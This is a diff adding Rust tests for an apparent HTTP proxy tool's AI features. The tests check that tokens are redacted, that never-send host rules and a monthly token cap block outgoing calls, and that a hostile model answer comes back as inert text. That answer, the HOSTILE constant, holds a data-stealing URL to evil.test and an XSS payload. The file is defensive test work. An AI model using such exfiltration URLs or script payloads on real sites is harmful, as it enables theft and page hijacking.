@@ -633,3 +633,134 @@ async fn a_hostile_or_broken_draft_is_returned_as_invalid_text_and_not_saved() {
     assert_eq!(c.checks().await.unwrap().len(), before);
     assert_eq!(m.count(), 1);
 }
+
+// ---- test ideas and the token cap -------------------------------------------------------------------------
+
+fn api_flow(s: &Stack) -> i64 {
+    let body = br#"{"user":"alice","role":"user","note":"visible request text"}"#;
+    let request = [
+        b"POST /api/profile HTTP/1.1\r\nHost: a.test\r\nAuthorization: Bearer topsecrettoken123\r\nContent-Type: application/json\r\nContent-Length: 56\r\n\r\n".as_slice(),
+        body.as_slice(),
+    ]
+    .concat();
+    recorded_exchange(
+        s,
+        "POST",
+        "/api/profile",
+        &request,
+        "Content-Type: application/json\r\n",
+        br#"{"ok":true,"visible":"response text"}"#,
+        None,
+    )
+}
+
+const HOSTILE: &str = "1. Try GET http://evil.test/steal?x=1\\n2. <img src=x onerror=alert(1)>";
+
+#[tokio::test]
+async fn test_ideas_show_the_redacted_request_and_response_and_come_back_as_inert_text() {
+    let s = stack(true).await;
+    let c = admin(&s).await;
+    let id = api_flow(&s);
+    let m = mock_answering(HOSTILE).await;
+    c.put_ai(&AiConfig {
+        monthly_call_cap: 5,
+        ..local(&m, None)
+    })
+    .await
+    .unwrap();
+
+    // The preview makes no connection, shows the request and the response, and has the secret redacted.
+    let pv = c.ai_ideas_preview(id).await.unwrap();
+    assert_eq!(m.count(), 0);
+    assert!(pv.system.contains("test ideas"), "{}", pv.system);
+    assert!(pv.text.contains("visible request text"), "{}", pv.text);
+    assert!(pv.text.contains("response text"), "{}", pv.text);
+    assert!(!pv.text.contains("topsecrettoken123"), "{}", pv.text);
+    assert_eq!(c.ai().await.unwrap().calls_used, 0);
+
+    // What is sent is the previewed text under the ideas instruction.
+    let out = c.ai_ideas(id, &pv.text).await.unwrap();
+    assert_eq!(m.count(), 1);
+    assert_eq!(m.body(0)["messages"][1]["content"], pv.text);
+    assert_eq!(m.body(0)["messages"][0]["content"], pv.system);
+    // The answer is text only. The request it names is not made: the mock saw the one model call and nothing else,
+    // and the engine has no code path from this text to the network.
+    assert!(out.text.contains("http://evil.test/steal"));
+    assert!(out.text.contains("<img src=x onerror=alert(1)>"));
+    assert_eq!(m.count(), 1);
+    assert_eq!(out.calls_used, 1);
+    assert!(out.tokens_used > 0 && out.tokens_cap > 0);
+
+    // An empty text is refused, and a flow that is not there is a 404.
+    assert_eq!(status_of(&c.ai_ideas(id, " ").await.unwrap_err()), 400);
+    assert_eq!(status_of(&c.ai_ideas(id + 999, "x").await.unwrap_err()), 404);
+    assert_eq!(status_of(&c.ai_ideas_preview(id + 999).await.unwrap_err()), 404);
+
+    // A host marked never send is refused for both calls, and nothing leaves.
+    c.put_ai(&AiConfig {
+        never_send: vec![rule("a.test")],
+        monthly_call_cap: 5,
+        ..local(&m, None)
+    })
+    .await
+    .unwrap();
+    assert_eq!(status_of(&c.ai_ideas_preview(id).await.unwrap_err()), 403);
+    assert_eq!(status_of(&c.ai_ideas(id, "text").await.unwrap_err()), 403);
+    assert_eq!(m.count(), 1);
+}
+
+#[tokio::test]
+async fn the_monthly_token_cap_refuses_a_call_that_would_pass_it_before_anything_is_sent() {
+    let s = stack(true).await;
+    let c = admin(&s).await;
+    let id = flow(&s);
+    let m = mock().await;
+    let cfg = AiConfig {
+        monthly_call_cap: 50,
+        monthly_token_cap: 1000,
+        ..local(&m, None)
+    };
+    // The cap has a floor, so a typo cannot lock the feature.
+    let e = c
+        .put_ai(&AiConfig {
+            monthly_token_cap: 10,
+            ..cfg.clone()
+        })
+        .await
+        .unwrap_err();
+    assert_eq!(status_of(&e), 400);
+    let st = c.put_ai(&cfg).await.unwrap();
+    assert_eq!((st.config.monthly_token_cap, st.tokens_used), (1000, 0));
+
+    // About 510 tokens in. The first call fits; a second of the same size would pass 1000 and is refused unsent.
+    let text = "lorem ipsum ".repeat(170);
+    let out = c.ai_explain(id, &text).await.unwrap();
+    assert_eq!(m.count(), 1);
+    assert!(
+        out.tokens_used > 500 && out.tokens_used < 1000,
+        "{}",
+        out.tokens_used
+    );
+    let used = c.ai().await.unwrap();
+    assert_eq!((used.calls_used, used.tokens_used), (1, out.tokens_used));
+    let e = c.ai_explain(id, &text).await.unwrap_err();
+    assert_eq!(status_of(&e), 429);
+    assert!(e.to_string().contains("token"), "{e}");
+    assert_eq!(m.count(), 1);
+    let after = c.ai().await.unwrap();
+    assert_eq!(
+        (after.calls_used, after.tokens_used),
+        (1, used.tokens_used),
+        "a refused call is not counted"
+    );
+    // A short text still fits, and raising the cap allows the long one again.
+    c.ai_explain(id, "short text").await.unwrap();
+    c.put_ai(&AiConfig {
+        monthly_token_cap: 5000,
+        ..cfg
+    })
+    .await
+    .unwrap();
+    c.ai_explain(id, &text).await.unwrap();
+    assert_eq!(m.count(), 3);
+}
